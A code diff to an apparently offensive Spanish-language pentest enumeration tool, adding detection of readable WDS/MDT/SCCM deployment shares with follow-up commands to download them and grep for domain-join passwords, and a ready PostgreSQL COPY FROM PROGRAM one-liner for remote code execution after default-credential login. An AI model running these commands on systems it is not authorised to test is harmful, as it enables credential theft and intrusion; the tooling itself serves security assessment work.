@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.18.0"
+__version__ = "2.19.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -3678,6 +3678,21 @@ def _smb_readable_shares(out):
     return list(dict.fromkeys(shares))
 
 
+# Shares de despliegue (WDS / MDT / SCCM): guardan credenciales de unión al dominio en claro o en
+# Base64 dentro de Bootstrap.ini / CustomSettings.ini / unattend.xml / imágenes .wim — vector de
+# AD clásico (el equipo de deployment usa una cuenta de dominio con permiso de join, y a veces más).
+# Nombres canónicos: REMINST (WDS), DeploymentShare$/MDTBuildLab$/MDTProduction$ (MDT),
+# SCCMContentLib$/SMSPKG$/SMSSIG$ (SCCM/ConfigMgr). Confirmado contra despliegues reales.
+_DEPLOY_SHARE_RE = re.compile(
+    r"REMINST|Deployment(?:Share)?|MDTBuildLab|MDTProduction|\bMDT\b|SCCMContentLib|SMSPKG|SMSSIG|OSDCloud",
+    re.I)
+
+
+def _deploy_shares(share_names):
+    """De una lista de nombres de share, los que son de despliegue (WDS/MDT/SCCM). Puro → testeable."""
+    return [s for s in share_names if _DEPLOY_SHARE_RE.search(s)]
+
+
 # Línea de `smbclient ls`: "  NOMBRE<relleno>ATRIBS   TAMAÑO  Www Mmm DD HH:MM:SS AAAA".
 # El recorrido recursivo intercala líneas "\subdir" que fijan el directorio actual.
 _SMB_LS_RE = re.compile(
@@ -3967,6 +3982,23 @@ def fp_smb(ip, ports, services, host, deep, base=None):
             shares = _smb_readable_shares(spider_out)
             if shares:
                 res["findings"].append(("info", f"SMB: spidering de {min(len(shares), 5)} share(s) legible(s): {', '.join(shares[:5])}"))
+            # WDS/MDT/SCCM: un share de despliegue legible casi siempre esconde la cuenta de unión al
+            # dominio (Bootstrap.ini/CustomSettings.ini/unattend.xml, a veces en Base64) → credencial AD.
+            _dep = _deploy_shares(shares)
+            if _dep:
+                _dep_f = (f"SMB: share(s) de despliegue WDS/MDT/SCCM legible(s) — {', '.join(_dep[:5])} — "
+                          "suelen guardar la credencial de unión al dominio en claro/Base64")
+                res["findings"].append(("alta", _dep_f))
+                _dep_u = spider_user or user or "USER"
+                _dep_cmds = [
+                    f"smbclient '//{ip}/{_dep[0]}' -U {shlex.quote(_dep_u)} -c 'recurse ON; prompt OFF; mget *'   # baja el share de despliegue",
+                    "grep -rinaE 'UserID|UserPassword|DomainAdmin|AdminPassword|JoinAccount|Pass(word)?=' . "
+                    "   # Bootstrap.ini / CustomSettings.ini → cuenta de unión al dominio",
+                    "# además: unattend.xml / sysprep.inf y, dentro de los .wim, 'Autounattend' (7z x boot.wim) → "
+                    "<Password><Value>…</Value>; las de MDT suelen venir en Base64 (descodifícalas)",
+                ]
+                res["next"] += _dep_cmds
+                _attach_cmd(res, _dep_f, _dep_cmds)
             for share in shares[:5]:
                 _smb_spider(res, ip, share, spider_user or "")
             # --spider: además del spider por NOMBRE (smbclient, arriba), spidering de
@@ -9912,9 +9944,9 @@ def footprint_services(ip, services, host, extra_domain, deep, webs_fp, base=Non
                 out.append(r)
             elif proto == "postgres":
                 out.append(fp_generic("postgres", "PostgreSQL", ip, ports, services, host, (), [
-                    f"psql -h {ip} -U postgres   # probar 'postgres' sin contraseña o postgres/postgres",
+                    f"psql -h {ip} -U postgres   # probar 'postgres' sin contraseña o postgres/postgres (nxc NO tiene protocolo postgres: la vía es psql)",
                     f"nmap -p{ports[0]['port']} --script pgsql-brute {ip}",
-                    "Si entras como superusuario: COPY cmd FROM PROGRAM 'id';  → RCE",
+                    f"psql -h {ip} -U postgres -c \"DROP TABLE IF EXISTS x; CREATE TABLE x(o text); COPY x FROM PROGRAM 'id'; SELECT * FROM x;\"   # RCE si eres superusuario (COPY FROM PROGRAM)",
                 ]))
             elif proto == "mongodb":
                 out.append(fp_generic("mongodb", "MongoDB", ip, ports, services, host, ("mongodb",), [
@@ -10765,9 +10797,11 @@ def cc_postgres(ip, ports, deep, domain=None):
             if ok:
                 _pgdc_f = f"PostgreSQL {port}: acceso con credencial por defecto {lbl} (confirmado)"
                 res["findings"].append(("critica", _pgdc_f))
-                _pgdc_cmd = f"psql -h {ip} -U {u}   # \\l lista bases; COPY ... FROM PROGRAM → RCE si eres superusuario"
-                res["next"].append(_pgdc_cmd)
-                _attach_cmd(res, _pgdc_f, [_pgdc_cmd])
+                _pgdc_cmd = f"psql -h {ip} -U {u}   # \\l lista bases; \\du busca un rol 'Superuser'"
+                _pg_rce = (f"psql -h {ip} -U {u} -c \"DROP TABLE IF EXISTS x; CREATE TABLE x(o text); "
+                           "COPY x FROM PROGRAM 'id'; SELECT * FROM x;\"   # RCE si eres superusuario (COPY FROM PROGRAM)")
+                res["next"] += [_pgdc_cmd, _pg_rce]
+                _attach_cmd(res, _pgdc_f, [_pgdc_cmd, _pg_rce])
                 _db_enum(res, "postgres", ip, port, u, pw, None)   # lista BBDD + tablas de las no de sistema
                 break
     return res
@@ -23493,6 +23527,10 @@ def selftest():
                   "SMB 172.16.7.3 445 DC01 NETLOGON        READ            Logon server share\n"
                   "SMB 172.16.7.3 445 DC01 SYSVOL          READ            Logon server share")
     assert _smb_readable_shares(_shares_sp) == ["Department Shares", "NETLOGON", "SYSVOL"], _smb_readable_shares(_shares_sp)
+    # WDS/MDT/SCCM: shares de despliegue (guardan la cuenta de unión al dominio) — detección por nombre.
+    assert _deploy_shares(["REMINST", "DeploymentShare$", "MDTBuildLab$", "SCCMContentLib$", "Users", "SYSVOL"]) == \
+        ["REMINST", "DeploymentShare$", "MDTBuildLab$", "SCCMContentLib$"]   # solo los de despliegue, no los normales
+    assert _deploy_shares(["Users", "NETLOGON", "Department Shares"]) == []   # ningún FP en shares corrientes
     spider_out = (
         "  id_rsa               A  1500  Tue Feb 25 13:03:22 2020\n"
         "  readme.md            A    10  Tue Feb 25 13:03:22 2020\n"
